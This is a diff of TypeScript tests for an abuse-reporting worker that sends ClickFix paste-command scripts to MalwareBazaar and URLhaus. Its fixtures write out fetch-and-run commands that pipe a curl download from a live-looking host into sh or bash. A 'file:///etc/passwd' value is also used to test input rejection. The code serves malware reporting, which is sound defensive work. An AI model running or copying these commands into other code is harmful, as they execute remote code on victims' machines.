@@ -14,6 +14,7 @@ import { AbuseRepository } from "../repository";
 import { AbuseWorker } from "./";
 import { IPHONE_USER_AGENT } from "../../browser/page";
 import { CORUNA_LOADER } from "../../malware/coruna_loader.fixture";
+import { sha256Hex } from "../../util/hash";
 import type { WebsiteHiddenFrame } from "../../website/types";
 
 useTemporaryDatabase();
@@ -415,5 +416,149 @@ describe("the file a malware page offers", () => {
 		const base = { submissionId: "1", pageUrl: PAGE_URL, finding: { finding: "malware" }, pasteCommands: [] };
 		expect(() => readInvestigationJobPayload({ ...base, offeredDownload: { url: "file:///etc/passwd", userAgent: CHROME, pageUrl: PAGE_URL, fileName: "x" } })).toThrow("malformed payload.offeredDownload");
 		expect(() => readInvestigationJobPayload({ ...base, offeredDownload: { url: "https://x.example/a.zip" } })).toThrow("malformed payload.offeredDownload");
+	});
+});
+
+describe("ClickFix paste-command reporting to MalwareBazaar and URLhaus (macorax.com regression)", () => {
+	const MACORAX = "https://macorax.com/";
+	const SCRIPT_URL = "https://5ztzs.angelinnhotels.com/ConvertImagesToWebP.sh";
+	const SCRIPT_BYTES = Buffer.from("#!/bin/bash\ncurl -s https://5ztzs.angelinnhotels.com/stage2 | sh\n");
+	const SCRIPT_SHA = sha256Hex(SCRIPT_BYTES);
+
+	test("uploads ClickFix .sh payload to MalwareBazaar and submits live URL to URLhaus when VT says benign, releasing both reports", async () => {
+		const submissionId = 701n;
+		await SubmissionsEntity.create({ id: submissionId, kind: "website", data: { kind: "website", website: { url: MACORAX } }, dedupeKey: `investigation:${submissionId.toString()}` });
+		const report = await reportConfirmedWebsiteAbuse({
+			submissionId,
+			urls: [MACORAX],
+			analysisText: "ClickFix clipboard hijack.",
+			reporter: {},
+			finding: { finding: "malware" },
+			screenshots: [{ filename: "website.png", png: SCREENSHOT }],
+			pasteCommands: extractPasteCommands(`curl -s '${SCRIPT_URL}' | bash`),
+		});
+
+		const sampleCalls: Array<{ corpusUploadAllowed?: boolean; extensionHint?: string; tags?: readonly string[]; deliveryMethod?: string; remoteName?: string }> = [];
+		const urlhausSubmissions: Array<{ url: string; tags?: readonly string[] }> = [];
+		const deps: Partial<InvestigationDependencies> = {
+			fetchPayload: async (url) => ({ url, finalUrl: url, body: SCRIPT_BYTES, contentType: "text/plain", fileName: "ConvertImagesToWebP.sh" }),
+			pipelineConfig: () => ({
+				storeRoot: undefined,
+				malwareBazaarAuthKey: "mb-key",
+				urlhausAuthKey: "mb-key",
+				virusTotalApiKey: "vt-key",
+				triageApiKey: undefined,
+				uploadPermitted: new Set(["virustotal" as const, "triage" as const, "malwarebazaar" as const]),
+				urlhausUploadPermitted: true,
+				retentionMs: 86_400_000,
+			}),
+			investigateSample: async (sample) => {
+				sampleCalls.push({
+					corpusUploadAllowed: sample.corpusUploadAllowed,
+					extensionHint: sample.extensionHint,
+					tags: sample.tags,
+					deliveryMethod: sample.deliveryMethod,
+					remoteName: sample.remoteName,
+				});
+				return {
+					sha256: SCRIPT_SHA,
+					action: { action: "upload", providers: ["malwarebazaar"] },
+					lookups: [
+						{ provider: "malwarebazaar", state: "not_found" },
+						{ provider: "virustotal", state: "known", verdict: "benign" },
+						{ provider: "triage", state: "not_configured" },
+					],
+					uploads: [{ provider: "malwarebazaar", state: "submitted", analysisId: SCRIPT_SHA, alreadyKnown: false }],
+				};
+			},
+			lookupUrlhaus: async () => ({ provider: "urlhaus", state: "not_found" }),
+			submitToUrlhaus: async (params) => {
+				urlhausSubmissions.push({ url: params.url, tags: params.tags });
+				return { state: "submitted", id: "881122", referenceUrl: "https://urlhaus.abuse.ch/url/881122/" };
+			},
+			reportRedirector: async () => undefined,
+			enrich: async (backend) => backend,
+			now: () => new Date("2026-12-01T08:00:00.000Z"),
+		};
+
+		expect(await workerWith(deps, "investigation-macorax-clickfix").processOne({ jobTypes: ["investigate_report"] })).toBeTrue();
+
+		expect(sampleCalls).toEqual([{
+			corpusUploadAllowed: true,
+			extensionHint: "sh",
+			tags: ["ClickFix", "sh"],
+			deliveryMethod: "web_download",
+			remoteName: "ConvertImagesToWebP.sh",
+		}]);
+		expect(urlhausSubmissions).toEqual([{ url: SCRIPT_URL, tags: ["ClickFix", "sh"] }]);
+
+		const reports = await AbuseRepository.listReportsForSubmission(submissionId);
+		expect(reports).toHaveLength(2);
+		for (const item of reports) {
+			expect(item.status).toBe("accepted");
+			expect(item.description).toContain(`MalwareBazaar classifies this file as malicious: https://bazaar.abuse.ch/sample/${SCRIPT_SHA}/.`);
+		}
+	});
+
+	test("offered downloads set corpusUploadAllowed=false and do not submit unverified URLs to URLhaus", async () => {
+		const submissionId = 702n;
+		const PAGE_URL = "https://unverified-app.cc/download";
+		const ZIP_URL = "https://cdn.unverified-app.cc/app.zip";
+		await SubmissionsEntity.create({ id: submissionId, kind: "website", data: { kind: "website", website: { url: PAGE_URL } }, dedupeKey: `investigation:${submissionId.toString()}` });
+		const report = await reportConfirmedWebsiteAbuse({
+			submissionId,
+			urls: [PAGE_URL],
+			analysisText: "Offered download.",
+			reporter: {},
+			finding: { finding: "malware" },
+			screenshots: [{ filename: "website.png", png: SCREENSHOT }],
+			offeredDownload: {
+				pageUrl: PAGE_URL,
+				url: ZIP_URL,
+				fileName: "app.zip",
+				contentType: "application/zip",
+				sizeBytes: 100,
+				sha256: SCRIPT_SHA,
+				userAgent: "Chrome/158",
+				inspection: { format: "zip_archive", signals: {}, endpoints: [], excerpts: [] },
+			},
+		});
+
+		let seenCorpusFlag: boolean | undefined;
+		let urlhausSubmits = 0;
+		const deps: Partial<InvestigationDependencies> = {
+			fetchPayload: async (url) => ({ url, finalUrl: url, body: Buffer.from("PK\x03\x04zip"), contentType: "application/zip", fileName: "app.zip" }),
+			pipelineConfig: () => ({
+				storeRoot: undefined,
+				malwareBazaarAuthKey: "mb-key",
+				urlhausAuthKey: "mb-key",
+				virusTotalApiKey: "vt-key",
+				uploadPermitted: new Set(["virustotal" as const, "malwarebazaar" as const]),
+				urlhausUploadPermitted: true,
+				retentionMs: 86_400_000,
+			}),
+			investigateSample: async (sample) => {
+				seenCorpusFlag = sample.corpusUploadAllowed;
+				return {
+					sha256: SCRIPT_SHA,
+					action: { action: "record_known_verdict", provider: "virustotal", verdict: "benign" },
+					lookups: [
+						{ provider: "malwarebazaar", state: "not_found" },
+						{ provider: "virustotal", state: "known", verdict: "benign" },
+					],
+					uploads: [],
+				};
+			},
+			lookupUrlhaus: async () => ({ provider: "urlhaus", state: "not_found" }),
+			submitToUrlhaus: async () => { urlhausSubmits++; return { state: "submitted" }; },
+			reportRedirector: async () => undefined,
+			enrich: async (backend) => backend,
+			now: () => new Date("2026-12-01T08:00:00.000Z"),
+		};
+
+		expect(await workerWith(deps, "investigation-offered-no-corpus").processOne({ jobTypes: ["investigate_report"] })).toBeTrue();
+		expect(seenCorpusFlag).toBeFalse();
+		expect(urlhausSubmits).toBe(0);
+		expect((await AbuseRepository.getReport(report.reportId))?.status).toBe("awaiting_malware_proof");
 	});
 });
